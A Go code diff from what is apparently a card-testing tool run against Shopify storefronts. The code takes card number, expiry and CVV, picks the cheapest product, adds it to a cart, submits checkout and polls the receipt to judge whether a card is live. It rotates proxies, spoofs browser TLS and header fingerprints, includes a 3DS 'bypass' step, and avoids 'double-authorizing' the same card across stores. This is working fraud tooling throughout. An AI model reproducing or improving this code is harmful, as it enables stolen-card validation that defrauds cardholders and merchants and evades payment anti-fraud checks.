@@ -2166,307 +2166,29 @@ var skipProductTypes = map[string]bool{
 
 var skipHandleKeywords = []string{"gift-card", "giftcard", "gift_card", "e-gift", "egift", "donation"}
 
-// fetchProductsWith pins the User-Agent/TLS/accept-language identity of the
-// product lookup to the same profile the cart and checkout steps will use, so
-// one card check looks like one browser instead of a new one per request. The
-// cookie jar is shared between the proxy and the direct attempt for the same
-// reason the main flow shares it: the Shopify session cookie set on the first
-// hop has to survive the second.
+// fetchProductsWith returns the top-ranked product candidate using the same
+// shared product discovery/ranking path as the rest of the card flow.
 func fetchProductsWith(ctx context.Context, domain, proxyStr string, uap UAProfile, acceptLang string, jar cookieJar) (*ProductResult, error) {
-	if !strings.HasPrefix(domain, "http") {
-		domain = "https://" + domain
-	}
-	proxyURL := buildProxyURL(proxyStr)
-
-	tryFetch := func(px string) ([]map[string]interface{}, error) {
-		// The card budget is the parent: a cancelled card aborts the fetch
-		// immediately instead of waiting out the per-hop timeout.
-		if ctx.Err() != nil {
-			return nil, ctx.Err()
-		}
-		client, err := newTLSClientJar(px, uap.TLS, jar)
-		if err != nil {
-			return nil, err
-		}
-		req, _ := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
-		req.Header = fhttp.Header{
-			"accept":             []string{"application/json, text/javascript, */*; q=0.01"},
-			"accept-language":    []string{acceptLang},
-			"referer":            []string{domain + "/"},
-			"x-requested-with":   []string{"XMLHttpRequest"},
-			"sec-fetch-dest":     []string{"empty"},
-			"sec-fetch-mode":     []string{"cors"},
-			"sec-fetch-site":     []string{"same-origin"},
-			fhttp.HeaderOrderKey: orderXHR,
-		}
-		applyUA(req.Header, uap)
-
-		// A dead proxy must not eat the whole card budget: 5s on the proxy
-		// hop, 8s on the direct hop. The previous 17s+17s pair was the main
-		// reason cards hit the 25s handler deadline.
-		fetchTimeout := 6 * time.Second
-		if px != "" {
-			fetchTimeout = 4 * time.Second
-		}
-		fctx, cancel := context.WithTimeout(ctx, fetchTimeout)
-		defer cancel()
-		req = req.WithContext(fctx)
-		resp, err := client.Do(req)
-		if err != nil {
-			return nil, err
-		}
-		defer resp.Body.Close()
-		// 429 / 503 - wait and retry once
-		if resp.StatusCode == 429 || resp.StatusCode == 503 {
-			io.Copy(io.Discard, resp.Body)
-			resp.Body.Close()
-			if !opsSleepCtx(ctx, time.Duration(400+rand.Intn(600))*time.Millisecond) {
-				return nil, ctx.Err()
-			}
-			req2, _ := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
-			req2.Header = req.Header
-			ctx2, cancel2 := context.WithTimeout(ctx, fetchTimeout)
-			defer cancel2()
-			req2 = req2.WithContext(ctx2)
-			resp2, err2 := client.Do(req2)
-			if err2 != nil {
-				return nil, err2
-			}
-			resp = resp2
-			defer resp.Body.Close()
-		}
-		if resp.StatusCode != 200 {
-			return nil, fmt.Errorf("HTTP %d", resp.StatusCode)
-		}
-		var data map[string]interface{}
-		if err := json.NewDecoder(resp.Body).Decode(&data); err != nil {
-			return nil, err
-		}
-		prods, _ := data["products"].([]interface{})
-		var out []map[string]interface{}
-		for _, p := range prods {
-			if pm, ok := p.(map[string]interface{}); ok {
-				out = append(out, pm)
-			}
-		}
-		return out, nil
-	}
-
-	var products []map[string]interface{}
-	var fetchErr error
-	if proxyURL != "" {
-		products, fetchErr = tryFetch(proxyURL)
-		if fetchErr != nil && ctx.Err() == nil {
-			// Only a proxy/transport fault poisons the proxy. A store-side
-			// 429/422/401 here is the site's answer, not a dead egress.
-			markProxyBadIfFault(proxyURL, fetchErr)
-		}
-	}
-	if fetchErr != nil || products == nil {
-		products, fetchErr = tryFetch("")
-	}
-	if fetchErr != nil {
-		return nil, fmt.Errorf("site error: %s", fetchErr.Error())
-	}
-	if len(products) == 0 {
-		return nil, fmt.Errorf("no products found")
-	}
-
-	scan := func(skipUnavail bool) *ProductResult {
-		bestPrice := float64(-1)
-		var best *ProductResult
-		for _, prod := range products {
-			ptype := strings.ToLower(fmt.Sprintf("%v", prod["product_type"]))
-			handle := strings.ToLower(fmt.Sprintf("%v", prod["handle"]))
-			if skipProductTypes[ptype] {
-				continue
-			}
-			skip := false
-			for _, kw := range skipHandleKeywords {
-				if strings.Contains(handle, kw) {
-					skip = true
-					break
-				}
-			}
-			if skip {
-				continue
-			}
-			variants, _ := prod["variants"].([]interface{})
-			for _, v := range variants {
-				vm, ok := v.(map[string]interface{})
-				if !ok {
-					continue
-				}
-				// Always skip variants that are explicitly marked unavailable (available:false).
-				// When skipUnavail=false we still respect the explicit false - only
-				// include variants where available is missing/non-boolean (no inventory tracking).
-				if avail, ok := vm["available"].(bool); ok && !avail {
-					continue
-				}
-				if rsp, ok := vm["requires_selling_plan"].(bool); ok && rsp {
-					continue
-				}
-				priceStr := fmt.Sprintf("%v", vm["price"])
-				priceStr = strings.ReplaceAll(priceStr, ",", "")
-				price, err := strconv.ParseFloat(priceStr, 64)
-				if err != nil || price <= 0 {
-					continue
-				}
-				ships := true
-				if rs, ok := vm["requires_shipping"].(bool); ok {
-					ships = rs
-				}
-				if bestPrice < 0 || price < bestPrice {
-					bestPrice = price
-					// vm["id"] comes from JSON as float64; must render as integer
-					vidStr := ""
-					switch vid := vm["id"].(type) {
-					case float64:
-						vidStr = strconv.FormatInt(int64(vid), 10)
-					case json.Number:
-						vidStr = vid.String()
-					default:
-						vidStr = fmt.Sprintf("%v", vid)
-					}
-					best = &ProductResult{
-						Site:             domain,
-						Price:            fmt.Sprintf("%.2f", price),
-						VariantID:        vidStr,
-						RequiresShipping: ships,
-						Handle:           handle,
-					}
-				}
-			}
-		}
-		return best
-	}
-
-	if r := scan(true); r != nil {
-		return r, nil
-	}
-	if r := scan(false); r != nil {
-		return r, nil
-	}
-	return nil, fmt.Errorf("no valid products with price > 0")
-}
-
-// fetchProductsPhysicalWith is the physical-only fallback, pinned to the same
-// browser identity as the running card check.
-func fetchProductsPhysicalWith(ctx context.Context, domain, proxyStr string, uap UAProfile, acceptLang string, jar cookieJar) (*ProductResult, error) {
-	res, err := fetchProductsWith(ctx, domain, proxyStr, uap, acceptLang, jar)
+	cands, _, err := fetchProductCandidatesWith(ctx, domain, proxyStr, uap, acceptLang, jar)
 	if err != nil {
 		return nil, err
 	}
-	// If the best pick already ships, return it directly.
-	if res != nil && res.RequiresShipping {
-		return res, nil
+	if len(cands) == 0 {
+		return nil, fmt.Errorf("no valid products with price > 0")
 	}
-	// Otherwise re-fetch with physicalOnly scan
-	proxyURL := buildProxyURL(proxyStr)
-	tryFetch2 := func(px string) ([]map[string]interface{}, error) {
-		if ctx.Err() != nil {
-			return nil, ctx.Err()
-		}
-		client2, e2 := newTLSClientJar(px, uap.TLS, jar)
-		if e2 != nil {
-			return nil, e2
-		}
-		req2, _ := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
-		req2.Header = fhttp.Header{
-			"accept":             []string{"application/json, text/javascript, */*; q=0.01"},
-			"accept-language":    []string{acceptLang},
-			"referer":            []string{domain + "/"},
-			"x-requested-with":   []string{"XMLHttpRequest"},
-			"sec-fetch-dest":     []string{"empty"},
-			"sec-fetch-mode":     []string{"cors"},
-			"sec-fetch-site":     []string{"same-origin"},
-			fhttp.HeaderOrderKey: orderXHR,
-		}
-		applyUA(req2.Header, uap)
-		ctx2, cancel2 := context.WithTimeout(ctx, 6*time.Second)
-		defer cancel2()
-		req2 = req2.WithContext(ctx2)
-		resp2, e2 := client2.Do(req2)
-		if e2 != nil {
-			return nil, e2
-		}
-		defer resp2.Body.Close()
-		if resp2.StatusCode != 200 {
-			io.Copy(io.Discard, resp2.Body)
-			return nil, fmt.Errorf("HTTP %d", resp2.StatusCode)
-		}
-		var d2 map[string]interface{}
-		if e2 := json.NewDecoder(resp2.Body).Decode(&d2); e2 != nil {
-			return nil, e2
-		}
-		prods2, _ := d2["products"].([]interface{})
-		var out2 []map[string]interface{}
-		for _, p2 := range prods2 {
-			if pm2, ok2 := p2.(map[string]interface{}); ok2 {
-				out2 = append(out2, pm2)
-			}
-		}
-		return out2, nil
+	return cands[0], nil
+}
+
+// fetchProductsPhysicalWith returns the top-ranked physical candidate.
+func fetchProductsPhysicalWith(ctx context.Context, domain, proxyStr string, uap UAProfile, acceptLang string, jar cookieJar) (*ProductResult, error) {
+	cands, _, err := fetchProductCandidatesWith(ctx, domain, proxyStr, uap, acceptLang, jar)
+	if err != nil {
+		return nil, err
 	}
-	var prods2 []map[string]interface{}
-	if proxyURL != "" {
-		prods2, _ = tryFetch2(proxyURL)
-	}
-	if len(prods2) == 0 {
-		prods2, _ = tryFetch2("")
-	}
-	var bestPrice float64 = -1
-	var bestProd *ProductResult
-	for _, p := range prods2 {
-		ptype := strings.ToLower(fmt.Sprintf("%v", p["product_type"]))
-		if skipProductTypes[ptype] {
-			continue
+	for _, c := range cands {
+		if c != nil && c.RequiresShipping {
+			return c, nil
 		}
-		handle := strings.ToLower(fmt.Sprintf("%v", p["handle"]))
-		for _, v := range p["variants"].([]interface{}) {
-			vm, ok := v.(map[string]interface{})
-			if !ok {
-				continue
-			}
-			// Only physical variants
-			ships := false
-			if rs, ok2 := vm["requires_shipping"].(bool); ok2 {
-				ships = rs
-			}
-			if !ships {
-				continue
-			}
-			if avail, ok2 := vm["available"].(bool); ok2 && !avail {
-				continue
-			}
-			priceStr := strings.ReplaceAll(fmt.Sprintf("%v", vm["price"]), ",", "")
-			price, err2 := strconv.ParseFloat(priceStr, 64)
-			if err2 != nil || price <= 0 {
-				continue
-			}
-			if bestPrice < 0 || price < bestPrice {
-				bestPrice = price
-				vidStr := ""
-				switch vid := vm["id"].(type) {
-				case float64:
-					vidStr = strconv.FormatInt(int64(vid), 10)
-				case json.Number:
-					vidStr = vid.String()
-				default:
-					vidStr = fmt.Sprintf("%v", vid)
-				}
-				bestProd = &ProductResult{
-					Site:             domain,
-					Price:            fmt.Sprintf("%.2f", price),
-					VariantID:        vidStr,
-					RequiresShipping: true,
-					Handle:           handle,
-				}
-			}
-		}
-	}
-	if bestProd != nil {
-		return bestProd, nil
 	}
 	return nil, fmt.Errorf("no physical products found")
 }
@@ -2491,6 +2213,11 @@ type CheckResult struct {
 	Gateway  string
 	Price    string
 	Currency string
+	// NoRetry marks a terminal, non-verdict outcome that must not be retried
+	// on another site. It is set once a submit has been accepted or an OTP /
+	// pending receipt could already have authorized the card; retrying another
+	// store in that state can double-authorize the same card.
+	NoRetry bool
 }
 
 // evalRetrySubmit properly evaluates a retry submit result: checks receipt type,
@@ -2508,7 +2235,7 @@ func evalRetrySubmit(ctx context.Context, sr map[string]interface{}, client brow
 	case "SubmitSuccess", "SubmitAlreadyAccepted", "SubmittedForCompletion", "SubmitSuccessWithReceipt":
 		rc := navMap(sr, "receipt")
 		if rc == nil || len(rc) == 0 {
-			return CheckResult{Success: false, Response: "Submit accepted but no receipt", Gateway: gateway, Price: totalPrice, Currency: currency}
+			return CheckResult{Success: false, Response: "Submit accepted but no receipt", NoRetry: true, Gateway: gateway, Price: totalPrice, Currency: currency}
 		}
 		rcType := fmt.Sprintf("%v", rc["__typename"])
 		if rcType == "ProcessedReceipt" {
@@ -2527,7 +2254,7 @@ func evalRetrySubmit(ctx context.Context, sr map[string]interface{}, client brow
 		}
 		rid := fmt.Sprintf("%v", rc["id"])
 		if rid == "" || rid == "<nil>" {
-			return CheckResult{Success: false, Response: "Submit accepted no receipt ID", Gateway: gateway, Price: totalPrice, Currency: currency}
+			return CheckResult{Success: false, Response: "Submit accepted no receipt ID", NoRetry: true, Gateway: gateway, Price: totalPrice, Currency: currency}
 		}
 		// Poll for the receipt verdict - the shared poll stage applies
 		// exactly the same classification as the main poll path.
@@ -2572,29 +2299,65 @@ type pollVerdict struct {
 // pollReceiptStage polls a receipt until it resolves and classifies it.
 //
 // The receipt id and the session token are the ones the submit stage produced.
-func pollReceiptStage(ctx context.Context, client browserClient, gqlURL string, gqlHeaders map[string]string, receiptID, sst, gateway, totalPrice, currency string, trace *opsTrace) CheckResult {
+func pollReceiptStage(ctx context.Context, client browserClient, gqlURL string, gqlHeaders map[string]string, receiptID, sst, gateway, totalPrice, currency string, trace *opsTrace) (res CheckResult) {
+	// A receipt only exists after submitForCompletion accepted the payment.
+	// Every outcome from here on is terminal for cross-site retry: retrying
+	// another store while the first receipt is still pending can double-auth.
+	defer func() { res.NoRetry = true }()
+
 	pollBody := map[string]interface{}{
 		"query":         queryPoll,
 		"variables":     map[string]interface{}{"receiptId": receiptID, "sessionToken": sst},
 		"operationName": "PollForReceipt",
 	}
-	if !opsSleepCtx(ctx, pollRetryDelay) {
-		return opsAbortResult(ctx, gateway, totalPrice, currency)
-	}
-	start := time.Now()
 	lastPollText := ""
 	// lastPendingCode keeps the code of a failure the seller named but that
 	// is not a verdict yet (a retryable FailedReceipt), so the exhaustion
 	// fallback below does not lose that evidence.
 	lastPendingCode := ""
-	for n := 0; n < pollMaxAttempts; n++ {
+	exhaustionResult := func(reason string) CheckResult {
+		if strings.Contains(lastPollText, "WaitingReceipt") || lastPendingCode != "" {
+			return CheckResult{Success: false, Response: "Change Proxy or Site", Code: lastPendingCode, Gateway: gateway, Price: totalPrice, Currency: currency}
+		}
+		return CheckResult{Success: false, Response: reason, Gateway: gateway, Price: totalPrice, Currency: currency}
+	}
+
+	// Keep the tail of the card budget for the handler response/unwind. If
+	// the budget is already spent, return the pending non-retryable state.
+	leftBudget := ctxBudgetRemaining(ctx, cardTailReserve)
+	if leftBudget <= 0 {
+		return exhaustionResult("Poll timeout: receipt still pending")
+	}
+	initialDelay := pollRetryDelay
+	// Never let the initial sleep consume the whole pollable window: keep at
+	// least half of the remaining budget for one final PollForReceipt request.
+	if initialDelay > leftBudget/2 {
+		initialDelay = leftBudget / 2
+	}
+	if !opsSleepCtx(ctx, initialDelay) {
+		if ctx.Err() != nil {
+			return opsAbortResult(ctx, gateway, totalPrice, currency)
+		}
+		return exhaustionResult("Poll timeout: receipt still pending")
+	}
+
+	start := time.Now()
+	// Poll until a terminal verdict or until the card budget (minus the tail
+	// reserve) is spent. Each wait is at least pollMinDelay, so this is bounded
+	// by the context deadline; the old fixed 8-attempt cap could abandon a
+	// pending receipt with half the card budget still unused.
+	for {
 		// The card budget ended: no new poll, the run is over.
 		if ctx.Err() != nil {
 			return opsAbortResult(ctx, gateway, totalPrice, currency)
 		}
+		left := ctxBudgetRemaining(ctx, cardTailReserve)
+		if left <= 0 {
+			return exhaustionResult("Poll timeout: receipt still pending")
+		}
 		// Wall-clock guard: a slow or broken proxy is not a bank decision.
 		if time.Since(start) > pollWallClockLimit {
-			return CheckResult{Success: false, Response: "Poll timeout: 60s elapsed", Gateway: gateway, Price: totalPrice, Currency: currency}
+			return exhaustionResult("Poll timeout: 60s elapsed")
 		}
 		_, pollText, pollErr := doGQLRequest(ctx, client, gqlURL, map[string]string{"operationName": "PollForReceipt"}, gqlHeaders, pollBody)
 		if pollErr != nil {
@@ -2603,13 +2366,22 @@ func pollReceiptStage(ctx context.Context, client browserClient, gqlURL string, 
 				return opsAbortResult(ctx, gateway, totalPrice, currency)
 			}
 			if isTimeoutErr(pollErr) {
-				// Silent retry on timeout: keep polling.
-				if !opsSleepCtx(ctx, pollRetryDelay) {
-					return opsAbortResult(ctx, gateway, totalPrice, currency)
+				// Silent retry on timeout: keep polling while the budget
+				// allows another round.
+				delay := pollRetryDelay
+				if left := ctxBudgetRemaining(ctx, cardTailReserve); delay > left {
+					return exhaustionResult("Poll timeout: receipt still pending")
+				}
+				if !opsSleepCtxBounded(ctx, delay, cardTailReserve) {
+					if ctx.Err() != nil {
+						return opsAbortResult(ctx, gateway, totalPrice, currency)
+					}
+					return exhaustionResult("Poll timeout: receipt still pending")
 				}
 				continue
 			}
-			// Transport failure: never a card decision.
+			// Transport failure: never a card decision. The submit was
+			// already accepted, so keep it terminal/non-retryable.
 			return CheckResult{Success: false, Response: cleanErr("Poll", pollErr), Code: "", Gateway: gateway, Price: totalPrice, Currency: currency}
 		}
 		lastPollText = pollText
@@ -2625,18 +2397,20 @@ func pollReceiptStage(ctx context.Context, client browserClient, gqlURL string, 
 		if delay <= 0 {
 			delay = pollRetryDelay
 		}
-		if !opsSleepCtx(ctx, delay) {
-			return opsAbortResult(ctx, gateway, totalPrice, currency)
+		left = ctxBudgetRemaining(ctx, cardTailReserve)
+		if left <= 0 || delay > left {
+			// No room for another poll plus the tail reserve. The final poll
+			// just ran (either a moment ago or the last one allowed), so stop
+			// with the pending state rather than overshooting the deadline.
+			return exhaustionResult("Poll timeout: receipt still pending")
+		}
+		if !opsSleepCtxBounded(ctx, delay, cardTailReserve) {
+			if ctx.Err() != nil {
+				return opsAbortResult(ctx, gateway, totalPrice, currency)
+			}
+			return exhaustionResult("Poll timeout: receipt still pending")
 		}
 	}
-	// The poll budget ran out: the receipt never resolved. Not a verdict,
-	// so the card is worth another try elsewhere. A pending failure that
-	// named a code keeps it, so the caller can tell a retryable /
-	// never-declined code from a plain pending receipt.
-	if strings.Contains(lastPollText, "WaitingReceipt") || lastPendingCode != "" {
-		return CheckResult{Success: false, Response: "Change Proxy or Site", Code: lastPendingCode, Gateway: gateway, Price: totalPrice, Currency: currency}
-	}
-	return CheckResult{Success: false, Response: "Poll timeout: receipt still pending", Gateway: gateway, Price: totalPrice, Currency: currency}
 }
 
 // pollClassifyBody classifies one poll body.
@@ -2816,7 +2590,7 @@ func pollStageAction(ctx context.Context, client browserClient, gqlURL string, g
 	if bypass != "" && bypass != "3DS_BYPASS_PENDING" {
 		resp = "OTP_REQUIRED | " + bypass
 	}
-	return pollVerdict{Final: true, Result: CheckResult{Success: true, Response: resp, Code: rawCodeValue(out.Code), Gateway: gateway, Price: totalPrice, Currency: currency}}
+	return pollVerdict{Final: true, Result: CheckResult{Success: true, Response: resp, Code: rawCodeValue(out.Code), NoRetry: true, Gateway: gateway, Price: totalPrice, Currency: currency}}
 }
 
 // attempt3DSBypass fetches the bank's offsite challenge URL.
@@ -2936,19 +2710,32 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 	}
 	deliveryRetried := false
 
-	var prod *ProductResult
+	var productCandidates []*ProductResult
 	if prodOverride != nil {
-		prod = prodOverride
+		productCandidates = []*ProductResult{prodOverride}
 	} else {
-		var fetchErr error
-		prod, fetchErr = fetchProductsWith(ctx, ourl, proxyStr, ua, acceptLang, jar)
+		cands, fetchFinalURL, fetchErr := fetchProductCandidatesWith(ctx, ourl, proxyStr, ua, acceptLang, jar)
 		if fetchErr != nil {
 			if ctx.Err() != nil {
 				return opsAbortResult(ctx, gateway, totalPrice, currency)
 			}
 			return CheckResult{Success: false, Response: fetchErr.Error(), Gateway: gateway, Price: totalPrice, Currency: currency}
 		}
+		productCandidates = cands
+		// A storefront entered as *.myshopify.com often redirects to a custom
+		// domain. Keep cart/checkout on the origin that actually served the
+		// product feed so the session cookies live on the same host.
+		if envEnabled("SHOPMOD_ORIGIN_ADOPT", true) {
+			if adopted := storeOriginFromURL(fetchFinalURL); adopted != "" && adopted != ourl {
+				log.Printf("[origin] storefront redirect %s -> %s", ourl, adopted)
+				ourl = adopted
+			}
+		}
 	}
+	if len(productCandidates) == 0 {
+		return CheckResult{Success: false, Response: "no products found", Gateway: gateway, Price: totalPrice, Currency: currency}
+	}
+	prod := productCandidates[0]
 	// If the proxy already failed the product fetch, switch this card to the
 	// direct client before cart/checkout. Otherwise every later request pays
 	// the same dead-proxy timeout and the card hits the 25s handler deadline.
@@ -3023,19 +2810,38 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 	// The cart XHR is fired from the product page in a real session (that is
 	// where the Add-to-cart button lives), so the product handle - when the
 	// product lookup found one - becomes the referer of the cart POST too.
-	cartProductURL := ""
-	if h := strings.TrimSpace(strings.TrimPrefix(prod.Handle, "/")); h != "" {
-		cartProductURL = ourl + "/products/" + h
+	cartJSONFirst := envEnabled("SHOPMOD_CART_JSON_FIRST", true)
+	cartVerifyEnabled := envEnabled("SHOPMOD_CART_VERIFY", true)
+	candidateReferer := func(p *ProductResult) (string, string) {
+		productURL := ""
+		if p != nil {
+			if h := strings.TrimSpace(strings.TrimPrefix(p.Handle, "/")); h != "" {
+				productURL = ourl + "/products/" + h
+			}
+		}
+		referer := ourl + "/"
+		if productURL != "" {
+			referer = productURL
+		}
+		return productURL, referer
 	}
-	cartReferer := ourl + "/"
-	if cartProductURL != "" {
-		cartReferer = cartProductURL
+	cartProductURL, cartReferer := candidateReferer(prod)
+
+	type cartAttemptResult struct {
+		OK          bool
+		Status      int
+		Err         error
+		SoldOut     bool
+		RateLimited bool
 	}
 
-	// doCartAdd tries form-encoded - JSON - fresh-variant fallback.
-	// On 429/503 it sleeps 1 s and retries once. Returns (ok, lastStatus, lastErr).
-	doCartAdd := func(c browserClient, vid string) (bool, int, error) {
+	// doCartAdd tries JSON-first (modern storefront fetch) then form-encoded
+	// on /cart/add.js, with one unified 429/503 backoff and a bounded form
+	// /cart/add fallback. A 200 is only accepted when the body is parseable
+	// JSON naming the requested variant; a soft HTML 200 is not "added".
+	doCartAdd := func(c browserClient, vid, referer string) cartAttemptResult {
 		cartURL2 := ourl + "/cart/add.js"
+		cartFormURL := ourl + "/cart/add"
 
 		setCartHeaders := func(req *fhttp.Request, ct string) {
 			req.Header = fhttp.Header{
@@ -3043,7 +2849,7 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 				"accept-language":  []string{acceptLang},
 				"content-type":     []string{ct},
 				"origin":           []string{ourl},
-				"referer":          []string{cartReferer},
+				"referer":          []string{referer},
 				"x-requested-with": []string{"XMLHttpRequest"},
 				"sec-fetch-dest":   []string{"empty"},
 				"sec-fetch-mode":   []string{"cors"},
@@ -3058,123 +2864,155 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 			applyUA(req.Header, ua)
 		}
 
-		tryOnce := func(vid2 string) (bool, int, error) {
-			// Attempt 1: form-encoded
-			cr, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
-			setCartHeaders(cr, "application/x-www-form-urlencoded")
-			cr = cr.WithContext(ctx)
-			cResp, cErr := c.Do(cr)
-			cStatus := 0
-			if cResp != nil {
-				cStatus = cResp.StatusCode
-				body, _ := io.ReadAll(cResp.Body)
-				cResp.Body.Close()
-				if cStatus != 200 {
-					b := string(body)
-					if len(b) > 300 {
-						b = b[:300]
-					}
-					log.Printf("[cart] variant=%s status=%d body=%s", vid2, cStatus, b)
+		bodyForEncoding := func(enc string) ([]byte, string) {
+			if enc == "json" {
+				var idVal interface{} = vid
+				if n, perr := strconv.ParseInt(vid, 10, 64); perr == nil {
+					idVal = n
 				}
+				b, _ := json.Marshal(map[string]interface{}{
+					"items": []interface{}{map[string]interface{}{"id": idVal, "quantity": 1}},
+				})
+				return b, "application/json"
 			}
-			if cErr == nil && cStatus == 200 {
-				return true, cStatus, nil
+			return []byte(fmt.Sprintf("id=%s&quantity=1", vid)), "application/x-www-form-urlencoded"
+		}
+
+		// postOnce performs one logical POST with the shared 429/503 retry.
+		postOnce := func(endpoint string, body []byte, ct string) (int, []byte, error) {
+			doPost := func() (*fhttp.Response, error) {
+				req, _ := fhttp.NewRequest("POST", endpoint, bytes.NewReader(body))
+				setCartHeaders(req, ct)
+				return c.Do(req.WithContext(ctx))
 			}
-			// 429/503 - rate limited, back off with jitter and retry once
-			if cStatus == 429 || cStatus == 503 {
-				if cStatus == 429 {
+			resp, err := doPost()
+			status := 0
+			var respBody []byte
+			if resp != nil {
+				status = resp.StatusCode
+				respBody, _ = io.ReadAll(io.LimitReader(resp.Body, 1<<20))
+				resp.Body.Close()
+			}
+			if err == nil && (status == 429 || status == 503) {
+				if status == 429 {
 					// A cold cart POST from a new session is easy to rate-limit.
 					// Load the storefront once on the same client/jar so Shopify
-					// sets its session cookies before the retry. The warm-up
-					// already requested this page when it ran, so a repeat is a no-op.
+					// sets its session cookies before the retry.
 					warmupDoc(c, ourl+"/", "")
 				}
 				if !opsSleepCtx(ctx, time.Duration(400+rand.Intn(600))*time.Millisecond) {
-					return false, cStatus, ctx.Err()
+					return status, respBody, ctx.Err()
 				}
-				cr3, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
-				setCartHeaders(cr3, "application/x-www-form-urlencoded")
-				cr3 = cr3.WithContext(ctx)
-				r3, e3 := c.Do(cr3)
-				if r3 != nil {
-					cStatus = r3.StatusCode
-					io.Copy(io.Discard, r3.Body)
-					r3.Body.Close()
+				resp2, err2 := doPost()
+				if resp2 != nil {
+					status = resp2.StatusCode
+					respBody, _ = io.ReadAll(io.LimitReader(resp2.Body, 1<<20))
+					resp2.Body.Close()
 				}
-				if e3 == nil && cStatus == 200 {
-					return true, cStatus, nil
+				if err2 != nil {
+					return status, respBody, err2
 				}
-				return false, cStatus, fmt.Errorf("rate limited (HTTP %d)", cStatus)
+				err = nil
 			}
-			// Attempt 2: JSON body
-			varIDInt := 0
-			fmt.Sscanf(vid2, "%d", &varIDInt)
-			jsonCD, _ := json.Marshal(map[string]interface{}{
-				"items": []interface{}{map[string]interface{}{"id": varIDInt, "quantity": 1}},
-			})
-			cr2, _ := fhttp.NewRequest("POST", cartURL2, bytes.NewReader(jsonCD))
-			setCartHeaders(cr2, "application/json")
-			cr2 = cr2.WithContext(ctx)
-			cResp2, cErr2 := c.Do(cr2)
-			if cResp2 != nil {
-				cStatus = cResp2.StatusCode
-				io.Copy(io.Discard, cResp2.Body)
-				cResp2.Body.Close()
-			}
-			return cErr2 == nil && cStatus == 200, cStatus, cErr2
+			return status, respBody, err
 		}
 
-		// Pre-cart jitter: breaks thundering-herd from parallel goroutines hitting Shopify simultaneously.
-		if !opsSleepCtx(ctx, time.Duration(rand.Intn(150)+50)*time.Millisecond) {
-			return false, 0, ctx.Err()
-		}
-		ok, st, err := tryOnce(vid)
-		if !ok && st == 422 {
-			// 422 can mean:
-			//  a) proxy IP is flagged - try same variant without proxy
-			//  b) variant OOS / removed - re-fetch a fresh product
-			// Try (a) first: re-attempt without proxy - sleep to avoid instant re-hit
-			if !opsSleepCtx(ctx, time.Duration(rand.Intn(200)+100)*time.Millisecond) {
-				return ok, st, ctx.Err()
+		soldOutHint := func(status int, body []byte) bool {
+			if status == 410 {
+				return true
 			}
-			if clientNP2, npErr := newFallbackClient(ua.TLS, jar, 7); npErr == nil {
-				cOld := c
-				c = clientNP2
-				ok2, st2, err2 := tryOnce(vid)
-				if ok2 {
-					// keep the no-proxy client for the rest of the flow
-					client = clientNP2
-					return ok2, st2, err2
+			if status != 422 {
+				return false
+			}
+			low := strings.ToLower(string(body))
+			return strings.Contains(low, "sold out") || strings.Contains(low, "unavailable") ||
+				strings.Contains(low, "cannot find variant") || strings.Contains(low, "selling plan")
+		}
+
+		// tryEncoding sends one encoding to /cart/add.js and validates the body.
+		tryEncoding := func(enc string) (bool, int, []byte, error, bool) {
+			body, ct := bodyForEncoding(enc)
+			status, respBody, err := postOnce(cartURL2, body, ct)
+			if err != nil {
+				return false, status, respBody, err, false
+			}
+			if status == 429 || status == 503 {
+				return false, status, respBody, fmt.Errorf("rate limited (HTTP %d)", status), true
+			}
+			if status == 200 {
+				if cartAddBodyConfirmed(respBody, vid) {
+					return true, status, respBody, nil, false
 				}
-				c = cOld // restore original client
-				// Try (b): fresh variant
-				freshProd, ferr := fetchProductsWith(ctx, ourl, "", ua, acceptLang, jar)
-				if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
-					c = clientNP2
-					ok3, st3, err3 := tryOnce(freshProd.VariantID)
-					if ok3 {
-						variantID = freshProd.VariantID
-						requiresShipping = freshProd.RequiresShipping
-						client = clientNP2
+				preview := string(respBody)
+				if len(preview) > 200 {
+					preview = preview[:200]
+				}
+				log.Printf("[cart] variant=%s status=200 but body is not a confirmed add: %.200s", vid, preview)
+				return false, status, respBody, errors.New("cart add 200 without confirmed variant"), false
+			}
+			preview := string(respBody)
+			if len(preview) > 300 {
+				preview = preview[:300]
+			}
+			log.Printf("[cart] variant=%s status=%d body=%s", vid, status, preview)
+			return false, status, respBody, nil, false
+		}
+
+		encodings := []string{"json", "form"}
+		if !cartJSONFirst {
+			encodings = []string{"form", "json"}
+		}
+		lastStatus := 0
+		var lastBody []byte
+		var lastErr error
+		rateLimited := false
+		for _, enc := range encodings {
+			if ctx.Err() != nil {
+				return cartAttemptResult{Status: lastStatus, Err: ctx.Err()}
+			}
+			ok, st, rb, err, rl := tryEncoding(enc)
+			lastStatus, lastBody, lastErr = st, rb, err
+			if rl {
+				rateLimited = true
+				break
+			}
+			if ok {
+				if cartVerifyEnabled {
+					present, conclusive := verifyCartVariant(ctx, c, ourl, vid, ua, acceptLang, referer)
+					if conclusive && !present {
+						log.Printf("[cart] variant=%s confirmed by /cart/add.js but missing from /cart.js", vid)
+						return cartAttemptResult{Status: st, Err: errors.New("cart verification failed: variant missing"), SoldOut: true}
 					}
-					return ok3, st3, err3
 				}
-				_ = st2
-				_ = err2
-			} else {
-				// fallback: just try fresh variant with original client
-				freshProd, ferr := fetchProductsWith(ctx, ourl, proxyStr, ua, acceptLang, jar)
-				if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
-					ok2, st2, err2 := tryOnce(freshProd.VariantID)
-					if ok2 {
-						variantID = freshProd.VariantID
-						requiresShipping = freshProd.RequiresShipping
-					}
-					return ok2, st2, err2
-				}
+				return cartAttemptResult{OK: true, Status: st}
+			}
+			if soldOutHint(st, rb) {
+				return cartAttemptResult{Status: st, Err: fmt.Errorf("variant unavailable (HTTP %d)", st), SoldOut: true}
 			}
 		}
-		return ok, st, err
